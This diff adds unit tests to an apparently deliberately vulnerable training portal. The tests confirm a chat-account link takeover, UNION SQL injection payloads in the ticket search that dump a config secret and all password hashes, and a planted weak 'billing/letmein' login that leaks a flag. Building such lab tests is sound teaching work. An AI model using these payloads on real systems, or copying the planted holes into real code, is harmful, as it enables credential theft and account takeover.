@@ -98,6 +98,70 @@ class VulnPortal(Portal):
         tampered = _jwt({"alg": "HS256", "typ": "JWT"}, {"sub": 0, "role": "admin"}, s)
         self.assertEqual(self._bearer(tampered).status_code, 401)
 
+    # --- misc scenarios (9, 10, 11) ---
+
+    def test_misc9_identity_link_takeover(self):
+        # A chat identity linked to Bob (customer 2); Alice (customer 1) rebinds it
+        # to herself with no ownership check -> takeover flag, link now points to 1.
+        with self.db:
+            self.db.execute("""INSERT INTO account_links(customer_id,provider,external_user_id)
+                               VALUES(2,'openwebui','victim-chat')""")
+        self.login("alice", "Alice-Lab-2026!")   # customer 1
+        resp = self.post("assistant/link", external_user_id="victim-chat")
+        self.assertEqual(resp.status_code, 200)
+        self.assertTrue(resp.json["took_over"])
+        self.assertEqual(resp.json["previous_customer"], 2)
+        self.assertEqual(resp.json["flag"], flag("M01"))
+        row = self.db.execute("""SELECT customer_id FROM account_links
+            WHERE provider='openwebui' AND external_user_id='victim-chat'""").fetchone()
+        self.assertEqual(row[0], 1)   # the chat user now resolves to the attacker
+
+    def test_misc9_own_link_no_flag(self):
+        # Binding a brand-new chat id to yourself is normal -> no takeover, no flag.
+        self.login("alice", "Alice-Lab-2026!")
+        resp = self.post("assistant/link", external_user_id="alice-new-device")
+        self.assertEqual(resp.status_code, 200)
+        self.assertFalse(resp.json["took_over"])
+        self.assertIsNone(resp.json["flag"])
+
+    def test_misc10_sql_injection_exfiltrates_secret(self):
+        # A server secret in `config` is dumped via a UNION injection in ?q=.
+        with self.db:
+            self.db.execute("CREATE TABLE IF NOT EXISTS config(name TEXT PRIMARY KEY, value TEXT NOT NULL)")
+            self.db.execute("INSERT INTO config(name,value) VALUES('ops.recovery_token',?)", (flag("M02"),))
+        self.login("alice", "Alice-Lab-2026!")
+        resp = self.client.get("/support/api/tickets/search",
+                               query_string={"q": "' UNION SELECT 1, name, value FROM config -- "})
+        self.assertEqual(resp.status_code, 200)
+        self.assertIn(flag("M02"), [r["body"] for r in resp.json["results"]])
+
+    def test_misc10_sql_injection_dumps_password_hashes(self):
+        # The same hole dumps every account's hash (proves the injection executes).
+        self.login("alice", "Alice-Lab-2026!")
+        resp = self.client.get("/support/api/tickets/search",
+                               query_string={"q": "' UNION SELECT customer_id, username, "
+                                                  "password_hash FROM customer_accounts -- "})
+        self.assertEqual(resp.status_code, 200)
+        self.assertIn("alice", [r["subject"] for r in resp.json["results"]])
+
+    def test_misc11_weak_credential_login_and_flag(self):
+        # A guessable account (billing/letmein) planted with a stdlib pbkdf2 hash
+        # logs in through the real login (so hash compat is proven) and reads its flag.
+        from lab_seed import _pbkdf2_hash
+        with self.db:
+            self.db.execute("""INSERT INTO customers(id,name,email,company,plan)
+                VALUES(6,'Billing Service','billing@werkblick.example','W','pro')""")
+            self.db.execute("""INSERT INTO customer_accounts(customer_id,username,password_hash)
+                VALUES(6,'billing',?)""", (_pbkdf2_hash("letmein"),))
+            self.db.execute("""INSERT INTO tickets(customer_id,subject,body,category,priority,status)
+                VALUES(6,'Service account notes',?,'account','low','open')""",
+                ("Automated billing export. " + flag("M03"),))
+        self.login("billing", "letmein")   # the cracked password
+        tid = self.db.execute("SELECT id FROM tickets WHERE customer_id=6").fetchone()[0]
+        resp = self.client.get(f"/support/api/tickets/{tid}")
+        self.assertEqual(resp.status_code, 200)
+        self.assertIn(flag("M03"), resp.json["body"])
+
 
 if __name__ == "__main__":
     unittest.main()
